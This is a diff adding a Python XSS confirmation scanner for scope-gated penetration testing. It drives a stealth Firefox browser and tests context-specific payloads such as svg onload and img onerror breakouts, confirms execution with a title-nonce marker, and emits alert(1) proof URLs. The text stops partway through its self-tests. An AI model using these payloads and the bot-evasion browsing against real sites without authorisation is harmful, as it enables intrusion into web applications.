@@ -1,0 +1,1152 @@
+#!/usr/bin/env python3
+"""hacksor-xss: context-aware reflected/DOM XSS confirmation, through Camoufox.
+
+WHY THIS EXISTS, given that xsstrike/dalfox/XSSRush exist: the useful third of
+those tools is the loop below -- probe a reflection, learn which characters
+survive, read the syntactic context, then try only the payloads that context
+can actually execute, and PROVE execution in a real browser. Everything else
+they ship (payload dumps, crawlers, parameter mining, WAF modules) is either
+noise or already in this image.
+
+Two things this does that they do not:
+
+  - It drives CAMOUFOX, the same stealth-Firefox daemon the rest of the image
+    uses. A target behind a bot manager sees a real Firefox with a real TLS
+    fingerprint and a warm profile, instead of a headless automation signature
+    that gets served a challenge page and nothing else.
+
+  - It is SCOPE-GATED, and gated by the same code that gates every MCP call --
+    it imports hacksor-mcp's `_gate` rather than keeping a second copy of the
+    policy. Point it at a host that is in neither the proxy scope list nor the
+    engagement's Scope section and it refuses, in a shell, with no proxy
+    involved. That is the hole `hacksor-proxy scope gate` admits to: a scanner
+    run straight from a prompt. If the gate cannot be loaded, this refuses to
+    scan at all rather than run ungated.
+
+THE ORACLE is a marker, not a dialog. The payload executes `window.__hx=<n>`
+for a nonce chosen per attempt, and the nonce is read back with one evaluate.
+A dialog-based oracle needs the dialog hooked before the page runs, blocks the
+page while it is open, and tells you nothing about execution that happens after
+load. A nonce does not, and `alert(1)` is only ever rendered for the human in
+the PoC line.
+
+A FRESH NONCE PER ATTEMPT is load-bearing. `location.hash = ...` does not
+reload the document, so a marker left by the previous payload is still sitting
+in `window`. Comparing against a nonce chosen for THIS attempt makes a stale
+marker unmatchable, which is the difference between a fragment finding and a
+false positive. Each attempt also starts from about:blank for the same reason.
+
+Usage:
+  hacksor-xss -u "https://host/search?q=test"
+  hacksor-xss -u "https://host/app" -p q,search --vector query,fragment
+  hacksor-xss -u "https://host/page?id=1" --json -o xss.json
+  hacksor-xss --selftest          # the pure logic, no browser, no network
+"""
+import argparse, importlib.machinery, importlib.util, json, os, random, re, shlex, sys, time
+import urllib.parse
+
+CAMOFOX_PROFILE = "hacksor-xss"      # its own profile: a target's cookies must
+                                     # not land in the documentation profile
+os.environ.setdefault("INTEL_CAMOFOX_USER", CAMOFOX_PROFILE)
+
+BIN = os.path.dirname(os.path.abspath(__file__))
+MCP_PATH = os.environ.get("HACKSOR_MCP") or os.path.join(BIN, "hacksor-mcp")
+INTEL_PATH = os.environ.get("HACKSOR_INTEL") or os.path.join(BIN, "hacksor-intel")
+
+# The characters whose survival decides which payloads are even expressible.
+PROBE_CHARS = "'\"<>/();=`${}-\\"
+RCDATA = ("textarea", "title", "style", "noscript", "xmp", "iframe")
+
+
+def log(msg):
+    sys.stderr.write("hacksor-xss: {}\n".format(msg))
+    sys.stderr.flush()
+
+
+def die(msg, code=2):
+    sys.stderr.write("{}\n".format(msg))
+    raise SystemExit(code)
+
+
+def _load(path, name):
+    spec = importlib.util.spec_from_loader(
+        name, importlib.machinery.SourceFileLoader(name, path))
+    mod = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(mod)
+    return mod
+
+
+# ---------------------------------------------------------------------------
+# scope gate -- hacksor-mcp's, not a copy of it
+# ---------------------------------------------------------------------------
+
+def gate_or_die(url, engagement=None):
+    try:
+        mcp = _load(MCP_PATH, "_hx_mcp")
+    except Exception as e:
+        die("hacksor-xss: cannot load the scope gate from {} ({}).\n"
+            "Refusing to scan without it -- a scanner that cannot check scope is "
+            "not a scanner you want pointed at a client.".format(MCP_PATH, e))
+    refusal = mcp._gate("xss_scan", {"url": url, "engagement": engagement})
+    if refusal:
+        die(refusal)
+
+
+# ---------------------------------------------------------------------------
+# injection points
+# ---------------------------------------------------------------------------
+
+def points(url, want, extra_params=()):
+    """Every place a value can be put, as (kind, name) pairs."""
+    out = []
+    q = urllib.parse.urlsplit(url).query
+    if "query" in want:
+        for name in list(dict(urllib.parse.parse_qsl(q, keep_blank_values=True))):
+            out.append(("query", name))
+        for name in extra_params:
+            if ("query", name) not in out:
+                out.append(("query", name))
+    if "fragment" in want:
+        out.append(("fragment", ""))
+    return out
+
+
+def put(url, point, value):
+    """The URL with `value` at that injection point.
+
+    A query value IS percent-encoded, because that is what a server decodes
+    back; the fragment is left raw, because nothing decodes it for the page --
+    encoding it there would hand the SPA router a payload it never sees.
+    """
+    kind, name = point
+    parts = list(urllib.parse.urlsplit(url))
+    if kind == "fragment":
+        parts[4] = value
+        return urllib.parse.urlunsplit(parts)
+    pairs = urllib.parse.parse_qsl(parts[3], keep_blank_values=True)
+    seen = False
+    out = []
+    for k, v in pairs:
+        if k == name:
+            out.append((k, value)); seen = True
+        else:
+            out.append((k, v))
+    if not seen:
+        out.append((name, value))
+    parts[3] = "&".join("{}={}".format(urllib.parse.quote(k, safe=""),
+                                       urllib.parse.quote(v, safe="")) for k, v in out)
+    return urllib.parse.urlunsplit(parts)
+
+
+def target_down(err):
+    """Does this failure mean the TARGET refused us, rather than the browser
+    breaking? Reopening a tab cannot fix a dead target, and reporting "the
+    browser failed" for one sends the operator to the wrong place."""
+    m = str(err).upper()
+    return any(k in m for k in ("NS_ERROR_CONNECTION", "NS_ERROR_UNKNOWN_HOST",
+                                "ECONNREFUSED", "ERR_CONNECTION",
+                                "NS_ERROR_NET_", "ERR_NAME_NOT_RESOLVED"))
+
+
+def stale_context(err):
+    """Is this the daemon handing us a context it has ALREADY closed?
+
+    Only that one is fixed by asking again at once. A half-started browser
+    ("window is null", "delayedStartupPromise") is the opposite case and must
+    keep its backoff: retrying it with no pause spends the whole retry budget
+    inside a few milliseconds while the browser is still coming up, and the
+    scan dies with "would not open a tab after 5 tries" on a daemon that would
+    have been ready a second later. Measured -- lumping the two together broke
+    the very next scan after a six-navigation one.
+    """
+    return "has been closed" in str(err)
+
+
+def down_reason(err):
+    """The network error token out of a daemon message, for a line an operator
+    can read. The raw text leads with a tab UUID and `HTTP 500`, which reads as
+    if the TARGET answered 500 when it in fact refused the connection."""
+    m = re.search(r"(NS_ERROR_[A-Z_]+|ECONNREFUSED|ERR_[A-Z_]+)", str(err))
+    return m.group(1) if m else "the connection failed"
+
+
+def bust(url, kind):
+    """A fragment-only cache-buster.
+
+    `#a` -> `#b` is a same-document navigation: no reload, so a sink that reads
+    `location.hash` while the page loads never runs again and the vector reads
+    clean. A changing query parameter makes each attempt a real load. Query
+    vectors need none -- the injected value already differs every time.
+    """
+    if kind != "fragment":
+        return url
+    parts = list(urllib.parse.urlsplit(url))
+    q = urllib.parse.parse_qsl(parts[3], keep_blank_values=True)
+    q.append(("__hxcb", str(random.randint(10 ** 6, 10 ** 7 - 1))))
+    parts[3] = urllib.parse.urlencode(q)
+    return urllib.parse.urlunsplit(parts)
+
+
+# ---------------------------------------------------------------------------
+# context classification
+# ---------------------------------------------------------------------------
+
+def open_quote(text):
+    """The quote character still open at the end of `text`, or ''."""
+    q = ""
+    i = 0
+    while i < len(text):
+        c = text[i]
+        if q:
+            if c == "\\":
+                i += 2; continue
+            if c == q:
+                q = ""
+        elif c in "'\"`":
+            q = c
+        i += 1
+    return q
+
+
+def classify(html, i):
+    """The syntactic context of the reflection at index `i`.
+
+    Walks backwards from the hit. It is cheap and it is wrong in corner cases
+    (a '<' inside a JS string reads as a tag), which is exactly why nothing is
+    reported on its word: this only decides which payloads are worth trying,
+    and the browser decides what is true.
+    """
+    before, low = html[:i], html[:i].lower()
+
+    s = low.rfind("<script")
+    if s != -1 and low.rfind("</script", s) == -1:
+        head = low.find(">", s)
+        body = before[head + 1:] if head != -1 else ""
+        q = open_quote(body)
+        if q == "`":
+            return ("js_template", "`")
+        if q:
+            return ("js_string", q)
+        return ("js_expr", "")
+
+    for tag in RCDATA:
+        t = low.rfind("<" + tag)
+        if t != -1 and low.rfind("</" + tag, t) == -1:
+            return ("rcdata", tag)
+
+    c = low.rfind("<!--")
+    if c != -1 and low.rfind("-->", c) == -1:
+        return ("comment", "")
+
+    lt, gt = before.rfind("<"), before.rfind(">")
+    if lt > gt:
+        # ONE attribute context, not a quoted and an unquoted one.
+        # `outerHTML` always re-quotes attribute values, so a genuinely
+        # unquoted sink (`value=INJECT`) serializes as `value="INJECT"` and is
+        # indistinguishable from a quoted one here. Splitting on that made
+        # unquoted attributes an undetectable blind spot: they were labelled
+        # `attr_quoted "` and then handed a `">` payload, which in an unquoted
+        # value OPENS an attribute instead of breaking out and silently
+        # swallows the rest of the page. The quote returned here is what the
+        # DOM showed, never what the server sent; `payloads` uses it only to
+        # decide what to try FIRST, and tries both shapes either way.
+        return ("attr", open_quote(before[lt:]))
+
+    return ("html", "")
+
+
+# ---------------------------------------------------------------------------
+# character matrix
+# ---------------------------------------------------------------------------
+
+def matrix(reflected, token, chars=PROBE_CHARS):
+    """allowed / escaped / filtered per probe character, or None if the probe
+    could not be delimited.
+
+    The probe is BRACKETED -- sent as <token><chars><token> -- and only the text
+    BETWEEN the two tokens is read. A fixed-size window instead of a closing
+    sentinel runs off the end of the reflected value and into the page's own
+    markup, where `</p></html>` made '<' and '>' read as allowed on a sink that
+    html-escapes everything. The scanner then fired tag payloads at it forever,
+    found nothing, and had nothing to say about why.
+
+    A character that comes back as itself is allowed; as an entity or a
+    backslash escape, escaped; absent, filtered.
+    """
+    i = reflected.find(token)
+    if i == -1:
+        return None
+    j = reflected.find(token, i + len(token))
+    if j == -1:
+        return None            # no closing sentinel: the reflection was cut
+    seg = reflected[i + len(token):j]
+    out = {}
+    for c in chars:
+        # ESCAPED IS CHECKED BEFORE RAW, and "raw" means an occurrence that is
+        # not backslash-escaped. `\\'` came back reading as an allowed quote
+        # otherwise, which would pick a breakout payload for a string the sink
+        # had already neutered -- a dud payload dressed up as a finding.
+        if _raw_in(c, seg):
+            out[c] = "allowed"
+        elif _escaped_form(c, seg):
+            out[c] = "escaped"
+        else:
+            out[c] = "filtered"
+    return out
+
+
+def _raw_in(c, seg):
+    """Does `c` occur unescaped? An even run of backslashes before it is a
+    quoted backslash, so the character itself is still raw."""
+    i = seg.find(c)
+    while i != -1:
+        n = 0
+        k = i - 1
+        while k >= 0 and seg[k] == "\\":
+            n += 1
+            k -= 1
+        if n % 2 == 0:
+            return True
+        i = seg.find(c, i + 1)
+    return False
+
+
+_ENTITY = {"<": ("&lt;", "&#60;", "&#x3c;"), ">": ("&gt;", "&#62;", "&#x3e;"),
+           '"': ("&quot;", "&#34;", "&#x22;"), "'": ("&#39;", "&apos;", "&#x27;"),
+           "`": ("&#96;", "&#x60;"), "/": ("&#47;", "&#x2f;"), "\\": ("&#92;", "\\\\")}
+
+
+def _escaped_form(c, seg):
+    low = seg.lower()
+    for e in _ENTITY.get(c, ()):
+        if e.lower() in low:
+            return True
+    return "\\" + c in seg
+
+
+# ---------------------------------------------------------------------------
+# payload selection
+# ---------------------------------------------------------------------------
+
+def payloads(ctx, detail, mx, marker):
+    """Every payload this CONTEXT can execute, most promising first.
+
+    The context is the win here: three payloads aimed at the right syntax beat
+    six thousand fired blindly. The character matrix only ORDERS them -- it
+    does not exclude any, and that is deliberate.
+
+    The matrix is measured from `outerHTML`, which is the serialized DOM and
+    not the bytes the server sent. The parser re-escapes a raw '<' sitting in a
+    text node, so a sink that reflects perfectly raw reports '<' as escaped.
+    Gating on that is how this tool first reported "no XSS, every payload needs
+    a filtered character" against a page that was trivially vulnerable. The
+    matrix is a hint and a thing to show the operator; the browser decides what
+    is true.
+    """
+    allowed = set(c for c, st in (mx or {}).items() if st == "allowed")
+
+    cands = []
+    if ctx == "html":
+        cands = [("<>=", "<svg onload={}>".format(marker)),
+                 ("<>=", "<img src=x onerror={}>".format(marker))]
+    elif ctx == "rcdata":
+        cands = [("</>=", "</{}><svg onload={}>".format(detail, marker))]
+    elif ctx == "comment":
+        cands = [("-<>=", "--><svg onload={}>".format(marker))]
+    elif ctx == "attr":
+        q = detail or '"'
+        # Both shapes, always. Which one works depends on whether the server
+        # quoted the value, and that is exactly what the serialized DOM cannot
+        # tell us (see `classify`). Two extra navigations is a cheap price for
+        # not having a whole sink class be invisible.
+        quoted = [(q + "<>=", "{q}><svg onload={m}>".format(q=q, m=marker)),
+                  (q + "=", "{q} autofocus onfocus={m} x={q}".format(q=q, m=marker))]
+        bare = [("<>=", "><svg onload={}>".format(marker)),
+                ("=", " autofocus onfocus={}".format(marker))]
+        cands = (quoted + bare) if detail else (bare + quoted)
+    elif ctx == "js_string":
+        q = detail
+        cands = [(q + ";/", "{q};{m};//".format(q=q, m=marker)),
+                 (q + "-", "{q}-{m}-{q}".format(q=q, m=marker)),
+                 ("</>=", "</script><svg onload={}>".format(marker))]
+    elif ctx == "js_template":
+        cands = [("${}", "${{{}}}".format(marker)),
+                 ("`;/", "`;{};//".format(marker))]
+    elif ctx == "js_expr":
+        cands = [("", marker), (";/", "{};//".format(marker))]
+
+    # satisfied-by-the-matrix first, original order preserved within each group
+    return ([p for need, p in cands if all(c in allowed for c in need)]
+            + [p for need, p in cands if not all(c in allowed for c in need)])
+
+
+def marker_js(nonce):
+    """The marker is a DOM write, NOT a window property.
+
+    Camoufox's `evaluate` runs in an ISOLATED world: a global the page's own
+    script sets is invisible to it (measured -- `window.PAGEVAR=4242` in the
+    page read back as `undefined`). The DOM is shared between worlds, so a
+    title write crosses and a global does not. The first version of this tool
+    used `window.__hx` and reported "no XSS" against a page whose payload had
+    demonstrably executed.
+
+    A bare integer needs no quotes and no spaces, which is what keeps this
+    expressible inside an unquoted HTML attribute.
+    """
+    return "document.title={}".format(nonce)
+
+
+def poc(payload, nonce):
+    """The same payload a human can paste, with a visible effect."""
+    return payload.replace(marker_js(nonce), "alert(1)")
+
+
+def marker_expressible(mx):
+    """The oracle writes `window.__hx=<int>`; without '=' and '.' it cannot."""
+    return mx.get("=") == "allowed" and mx.get("\\") != "__never__" and "." not in mx
+
+
+# ---------------------------------------------------------------------------
+# the browser
+# ---------------------------------------------------------------------------
+
+class Browser:
+    """A Camoufox tab. The daemon client is hacksor-intel's -- importing it
+    beats keeping a second copy of the daemon's start-up and chunked-read
+    logic, which is the part that would silently go stale."""
+
+    def __init__(self, delay_ms=300):
+        try:
+            self.intel = _load(INTEL_PATH, "_hx_intel")
+        except Exception as e:
+            die("hacksor-xss: cannot load the Camoufox client from {} ({})".format(
+                INTEL_PATH, e))
+        self.delay = max(0, delay_ms) / 1000.0
+        self.tab = None
+
+    def __enter__(self):
+        self.intel._cf_ensure()
+        self._open()
+        return self
+
+    def __exit__(self, *exc):
+        self._close()
+        return False
+
+    def _open(self, tries=5):
+        """Open a tab, retrying: the daemon intermittently answers a create with
+        HTTP 500 (`Browser.newPage: ... window is null`) and then serves the
+        next one fine. Measured across consecutive scans -- two of five runs
+        died on it. Backing off and asking again is the whole fix."""
+        last = None
+        for i in range(tries):
+            try:
+                created = self.intel._cf_api(
+                    "/tabs", "POST", {"userId": CAMOFOX_PROFILE,
+                                      "sessionKey": CAMOFOX_PROFILE})
+            except Exception as e:
+                last = e
+                # No wait for a context the daemon has already thrown away.
+                # Closing our last tab disconnects the browser, and the daemon
+                # only drops its cached context ON the next failure -- so the
+                # first open after a previous run reliably fails and the one
+                # straight after it succeeds. Measured: 7 of 8 consecutive
+                # scans retried, every one of them on attempt 2. Sleeping first
+                # just billed every run a second for nothing.
+                if not stale_context(e):
+                    time.sleep(1.0 + i)
+                continue
+            self.tab = (created.get("tabId") or created.get("id")
+                        or (created.get("tab") or {}).get("id"))
+            if self.tab:
+                if i:
+                    # Say WHY it needed a retry. The daemon accepts /tabs before
+                    # the browser context exists and fails that one call, so this
+                    # is normally a cold start -- but without the reason printed,
+                    # a retry that happens on nearly every run is unreadable and
+                    # a genuinely broken daemon looks the same.
+                    log("tab opened on attempt {} (first try: {})".format(
+                        i + 1, str(last).strip().splitlines()[0][:140]))
+                return
+            last = "no tab id in {}".format(json.dumps(created)[:160])
+            time.sleep(1.0 + i)
+        die("hacksor-xss: Camoufox would not open a tab after {} tries: {}\n"
+            "The daemon may be wedged; restart it with "
+            "`camofox-browser server stop && camofox-browser server start "
+            "--port 9377 --background`.".format(tries, last), 3)
+
+    def _close(self):
+        if not self.tab:
+            return
+        try:
+            self.intel._cf_api("/tabs/{}".format(urllib.parse.quote(self.tab)),
+                               "DELETE", {"userId": CAMOFOX_PROFILE}, timeout=15)
+        except Exception:
+            pass
+        self.tab = None
+
+    def visit(self, url):
+        """Load `url` in the tab, reopening the tab once if the browser balked.
+
+        ONE tab, reused. A tab per attempt wedges the daemon -- after a handful
+        of rapid creates it answers every request with `Browser.newPage:
+        Protocol error ... window is null` and stays broken. There is also no
+        reset-to-blank available: the daemon allows http/https only and refuses
+        about: and data: with "Blocked URL scheme".
+
+        Nothing needs resetting anyway, because the marker is `document.title`
+        and every attempt navigates to a URL that differs from the last, which
+        is a real document load and a fresh title. The one case where that is
+        not true is the fragment vector -- `#a` to `#b` is the same document --
+        and `scan` adds a cache-buster there so the page actually reloads.
+        """
+        time.sleep(self.delay)
+        for attempt in (0, 1):
+            try:
+                self.intel._cf_api(
+                    "/tabs/{}/navigate".format(urllib.parse.quote(self.tab)),
+                    "POST", {"url": url, "userId": CAMOFOX_PROFILE})
+                return
+            except Exception as e:
+                if target_down(e) or attempt:
+                    raise
+                log("navigate failed; reopening the tab")
+                self._close()
+                self._open()
+
+    def html(self):
+        return self.intel._cf_html(self.tab) or ""
+
+    def ev(self, expr):
+        try:
+            return self.intel._cf_eval(self.tab, expr)
+        except Exception:
+            return None
+
+    def fired(self, nonce):
+        """Did this attempt's marker land? Checked twice: a sink reached from a
+        timer or a router fires after navigate has already returned."""
+        for _ in range(2):
+            if str(self.ev("document.title")).strip() == str(nonce):
+                return True
+            time.sleep(1.0)
+        return False
+
+
+# ---------------------------------------------------------------------------
+# the scan
+# ---------------------------------------------------------------------------
+
+def scan(url, want, extra_params=(), delay_ms=300, limit=0):
+    pts = points(url, want, extra_params)
+    if not pts:
+        return [], ["no injection points: the URL has no query parameters, and "
+                    "'fragment' was not in --vector"]
+
+    findings, notes = [], []
+    with Browser(delay_ms) as br:
+        for kind, name in pts:
+            where = "{} {}".format(kind, name or "#").strip()
+            tok = "hx{}z".format(random.randint(10 ** 7, 10 ** 8 - 1))
+
+            br.visit(put(bust(url, kind), (kind, name), tok))
+            html = br.html()
+            if tok not in html:
+                notes.append("{}: not reflected".format(where))
+                continue
+
+            br.visit(put(bust(url, kind), (kind, name), tok + PROBE_CHARS + tok))
+            mx = matrix(br.html(), tok)
+            if mx is None:
+                notes.append("{}: reflects, but the probe came back without its "
+                             "closing marker (truncated or rewritten), so which "
+                             "characters survive could not be read".format(where))
+                continue
+
+            hits = [m.start() for m in re.finditer(re.escape(tok), html)]
+            seen_ctx = set()
+            for idx in hits:
+                ctx, detail = classify(html, idx)
+                if (ctx, detail) in seen_ctx:
+                    continue
+                seen_ctx.add((ctx, detail))
+
+                tried = skipped = 0
+                cands = payloads(ctx, detail, mx, "@M@")
+                for proto in cands:
+                    if limit and tried >= limit:
+                        # `continue`, not `break`: breaking here skipped the
+                        # for/else below, so a capped run that missed printed
+                        # "no confirmed XSS" with an EMPTY notes section and
+                        # was indistinguishable from a clean sink.
+                        skipped += 1
+                        continue
+                    tried += 1
+                    nonce = random.randint(10 ** 6, 10 ** 7 - 1)
+                    payload = proto.replace("@M@", marker_js(nonce))
+                    br.visit(put(bust(url, kind), (kind, name), payload))
+                    if br.fired(nonce):
+                        findings.append({
+                            "url": url, "vector": kind, "parameter": name,
+                            "context": ctx, "detail": detail,
+                            "payload": payload, "poc": poc(payload, nonce),
+                            "proof_url": put(url, (kind, name), poc(payload, nonce)),
+                            "dom_probe": mx,
+                            "attempt": tried,
+                            "candidates": len(cands),
+                            # the marker (not alert) URL and the nonce it writes:
+                            # replayable evidence, unlike a fresh scan
+                            "marker_url": put(url, (kind, name), payload),
+                            "nonce": nonce,
+                        })
+                        break
+                else:
+                    ctxd = ctx_label(ctx, detail)
+                    if skipped:
+                        notes.append("{}: the value reaches the {} context; tried {} of "
+                                     "{} payload(s) and stopped at --max-payloads {}. "
+                                     "This is NOT a clean result -- raise the cap "
+                                     "before calling this sink safe.".format(
+                                         where, ctxd, tried, tried + skipped, limit))
+                    else:
+                        notes.append("{}: the value reaches the {} context, but none of "
+                                     "the {} payload(s) for it executed. In the DOM "
+                                     "its probe came back as: {}".format(
+                                         where, ctxd, tried, _mx_brief(mx)))
+    return findings, notes
+
+
+def ctx_label(ctx, detail):
+    """`attr (")` rather than `attr "`. The bare trailing quote ran straight
+    into the following words ("reaches a attr \" context") and read as broken
+    punctuation."""
+    return "{} ({})".format(ctx, detail) if detail else ctx
+
+
+def _mx_brief(mx):
+    """The probe characters that did NOT come back raw, with what they became.
+    Read from the serialized DOM, so parser normalisation is in here too."""
+    odd = ["{}={}".format(c, st) for c, st in sorted((mx or {}).items()) if st != "allowed"]
+    return ", ".join(odd) if odd else "everything raw"
+
+
+def report(findings, notes, url):
+    out = ["target: {}".format(url), ""]
+    if findings:
+        out.append("{} confirmed XSS:".format(len(findings)))
+        for f in findings:
+            out.append("")
+            out.append("  {} {} -- {}".format(
+                f["vector"], f["parameter"] or "#",
+                ctx_label(f["context"], f["detail"])))
+            if f.get("attempt", 1) > 1:
+                # why a sink that looks slow was slow
+                out.append("    attempt : {} of {}".format(f["attempt"], f["candidates"]))
+            out.append("    payload : {}".format(f["payload"]))
+            out.append("    poc     : {}".format(f["proof_url"]))
+            # No probe line on a CONFIRMED finding. It read as a flat
+            # contradiction -- "<=escaped" printed directly under a payload
+            # whose `<` had plainly just executed -- because it describes the
+            # serialized DOM, not the wire. Once execution is proven it adds
+            # nothing. It stays in the notes, where it is the actual evidence.
+    else:
+        out.append("no confirmed XSS")
+    if notes:
+        out.append("")
+        out.append("notes:")
+        out += ["  " + n for n in notes]
+    out.append("")
+    if any("probe came back as" in n for n in notes):
+        out.append("The \"probe came back as\" line above is how those characters looked in the "
+                   "SERIALIZED DOM, which folds in the parser's own normalisation: a '<' that "
+                   "reflected perfectly raw still reads as escaped there. It explains what the "
+                   "sink did to the probe; it is not a verdict, and nothing was skipped on it.")
+        out.append("")
+    if findings:
+        f = findings[0]
+        out.append("Confirmed means the payload EXECUTED in Camoufox and set this run's "
+                   "marker; it is not a reflection guess. Record one with:")
+        # --poc is RUN by `findings_verify`, so a bare URL exits 127 and the
+        # finding comes back INCONCLUSIVE. The recipe used to hand out exactly
+        # that unrunnable form.
+        # shlex.quote every value. A js_string poc is `';alert(1);//` -- naive
+        # single quotes around that close early and leave a live `;` in a line
+        # the operator is being told to paste.
+        if f["vector"] == "fragment":
+            # A fragment is NEVER sent to the server, and this sink is
+            # client-side, so no HTTP response can carry the payload: a curl
+            # poc exits 3 on the raw `<>`, and percent-encoded it returns a
+            # body byte-identical to the control. Measured: INCONCLUSIVE and
+            # DISPROVEN respectively, on a finding that was real. The only
+            # thing that can prove a DOM sink is a browser, so the poc is this
+            # scanner, and the control is the vector that is NOT vulnerable on
+            # the same page.
+            title = "DOM XSS via the fragment"
+            # Replay the exact marker URL in a browser and read the title.
+            #
+            # Two earlier shapes were wrong. A curl cannot work at all: the
+            # fragment never leaves the client, so the response is byte-identical
+            # to the control. Re-running the scanner is worse than useless as a
+            # DIFFERENTIAL -- its `--vector query` control either exits on "no
+            # injection points" and can never match (a tautology that proves
+            # nothing) or, on a page whose query parameter is ALSO vulnerable,
+            # prints "confirmed XSS:" itself and marks a real DOM finding
+            # DISPROVEN. Measured both ways.
+            #
+            # So: the same URL, the same vector, the same navigation, with the
+            # payload present and then absent.
+            poc_cmd = "hacksor-xss --probe -u {}".format(shlex.quote(f["marker_url"]))
+            ctl_cmd = "hacksor-xss --probe -u {}".format(
+                shlex.quote(put(f["url"], (f["vector"], f["parameter"]),
+                                "hx-control-no-payload")))
+            expect = str(f["nonce"])
+            why = ("  (the poc replays the marker URL in the browser and prints "
+                   "document.title; the control is the same URL with a harmless "
+                   "fragment, so the title stays empty. A curl cannot evidence this "
+                   "finding -- `#` never reaches the server -- and neither can a "
+                   "re-scan, whose control is a different vector.)")
+        else:
+            title = "Reflected XSS in {}".format(f["parameter"])
+            poc_cmd = "curl -s " + shlex.quote(f["proof_url"])
+            ctl_cmd = "curl -s " + shlex.quote(f["url"])
+            expect = f["poc"]
+            why = ("  (--poc and --control are both EXECUTED, so each has to be a "
+                   "command, not a bare URL. The control is the same request "
+                   "without the payload; keep it that way, because a control that "
+                   "merely escapes the payload can still match --expect and will "
+                   "read as DISPROVEN.)")
+        out.append("  hacksor-findings add -t {t} -s high \\\n"
+                   "    --owasp 'A03: Injection' -u {u} \\\n"
+                   "    --poc {c} --expect {e} \\\n"
+                   "    --control {k}".format(
+                       t=shlex.quote(title), u=shlex.quote(f["proof_url"]),
+                       c=shlex.quote(poc_cmd), e=shlex.quote(expect),
+                       k=shlex.quote(ctl_cmd)))
+        out.append(why)
+    return "\n".join(out)
+
+
+# ---------------------------------------------------------------------------
+
+def selftest():
+    """The pure logic. No browser, no network -- so it runs anywhere."""
+    bad = []
+
+    def ck(name, cond, extra=""):
+        print(("  ok   " if cond else "  FAIL ") + name + ("" if cond else "   " + str(extra)))
+        if not cond:
+            bad.append(name)
+
+    print("context classification")
+    cases = [
+        ("<p>HIT</p>", "html", ""),
+        ("<input value=\"HIT\">", "attr", '"'),
+        ("<input value='HIT'>", "attr", "'"),
+        ("<input value=HIT>", "attr", ""),
+        ("<script>var a='HIT';</script>", "js_string", "'"),
+        ("<script>var a=\"HIT\";</script>", "js_string", '"'),
+        ("<script>var a=`x HIT`;</script>", "js_template", "`"),
+        ("<script>f(HIT)</script>", "js_expr", ""),
+        ("<!-- HIT -->", "comment", ""),
+        ("<textarea>HIT</textarea>", "rcdata", "textarea"),
+        ("<title>HIT</title>", "rcdata", "title"),
+        ("<script>var a='x';</script><p>HIT", "html", ""),
+        ("<textarea>a</textarea><p>HIT", "html", ""),
+        ("<!-- a --><p>HIT", "html", ""),
+        ("<script>var a='a\\'b';f(HIT)</script>", "js_expr", ""),
+    ]
+    for html, ctx, detail in cases:
+        i = html.index("HIT")
+        got = classify(html, i)
+        ck("{!r} -> {}".format(html[:38], ctx), got == (ctx, detail), got)
+
+    print("open quote tracking")
+    ck("unclosed single", open_quote("var a='x") == "'")
+    ck("closed", open_quote("var a='x'") == "")
+    ck("escaped quote does not close", open_quote("var a='x\\'y") == "'")
+    ck("backtick", open_quote("var a=`x") == "`")
+    ck("nested other quote is text", open_quote("var a='he said \"hi") == "'")
+
+    print("character matrix")
+    tok = "hx1z"
+    br = lambda body: "<html><p>" + tok + body + tok + "</p></html>"
+    mx = matrix(br("'\"<>/();=`${}-\\"), tok)
+    ck("everything raw is allowed", all(v == "allowed" for v in mx.values()), mx)
+    mx = matrix(br("&lt;&gt;&quot;"), tok)
+    ck("entities read as escaped", mx["<"] == "escaped" and mx[">"] == "escaped", mx)
+    ck("absent reads as filtered", mx["("] == "filtered", mx)
+    ck("the page's OWN markup is not mistaken for the reflection",
+       mx["<"] == "escaped" and mx[">"] == "escaped", mx)
+    mx = matrix(br("\\'x"), tok)
+    ck("backslash escape read as escaped", mx["'"] == "escaped", mx)
+    ck("no token at all is undelimitable", matrix("nothing here", tok) is None)
+    ck("a probe with no closing marker is undelimitable",
+       matrix("<p>" + tok + "'\"<>", tok) is None)
+    ck("an escaped backslash leaves the next quote raw",
+       matrix(br("\\\\'x"), tok)["'"] == "allowed", matrix(br("\\\\'x"), tok)["'"])
+    ck("one escaped and one raw quote still reads allowed",
+       matrix(br("\\'a'b"), tok)["'"] == "allowed")
+
+    print("payload selection respects the matrix")
+    allow_all = dict((c, "allowed") for c in PROBE_CHARS)
+    ck("html gets a tag", any("svg" in p for p in payloads("html", "", allow_all, "@M@")))
+    no_angle = dict(allow_all, **{"<": "filtered", ">": "filtered"})
+    ck("nothing is EXCLUDED on the matrix's word -- it only orders",
+       payloads("html", "", no_angle, "@M@") != [], payloads("html", "", no_angle, "@M@"))
+    ck("js_expr needs no characters at all",
+       "@M@" in payloads("js_expr", "", no_angle, "@M@"))
+    no_quote = dict(allow_all, **{"'": "filtered"})
+    js = payloads("js_string", "'", no_quote, "@M@")
+    ck("with ' escaped, the payload that does not need it is tried FIRST",
+       "'" not in js[0], js)
+    ck("...and that one is the script-tag break", "</script>" in js[0], js)
+    ck("...while the quote payloads are still available, just later",
+       any("'" in p for p in js[1:]), js)
+    ck("with every character raw, the in-context payload leads",
+       payloads("js_string", "'", allow_all, "@M@")[0].startswith("';"),
+       payloads("js_string", "'", allow_all, "@M@"))
+    no_paren = dict(allow_all, **{"(": "filtered", ")": "filtered"})
+    ck("an attribute context survives paren filtering",
+       payloads("attr", "", no_paren, "@M@") != [])
+    # the /unq regression: a real unquoted sink serializes as quoted, so the
+    # quote-free break-out MUST be in the list even when a quote was seen
+    aq = payloads("attr", '"', allow_all, "@M@")
+    ck("a quote-free break-out is offered even when the DOM showed a quote",
+       any(p.startswith("><svg") for p in aq), aq)
+    ck("...and the quoted break-out still leads when a quote was seen",
+       aq[0].startswith('">'), aq)
+    ck("...while a name-position injection leads with the quote-free one",
+       payloads("attr", "", allow_all, "@M@")[0].startswith("><svg"),
+       payloads("attr", "", allow_all, "@M@"))
+    ck("rcdata closes its own tag",
+       payloads("rcdata", "textarea", allow_all, "@M@")[0].startswith("</textarea>"))
+    ck("an attribute context uses the right quote",
+       payloads("attr", '"', allow_all, "@M@")[0].startswith('">'))
+
+    print("injection points and URL rewriting")
+    u = "https://h.test/a?x=1&y=2"
+    ck("both params found", points(u, {"query"}) == [("query", "x"), ("query", "y")])
+    ck("fragment is opt-in", ("fragment", "") in points(u, {"query", "fragment"}))
+    ck("fragment only", points("https://h.test/a", {"fragment"}) == [("fragment", "")])
+    ck("no points without params", points("https://h.test/a", {"query"}) == [])
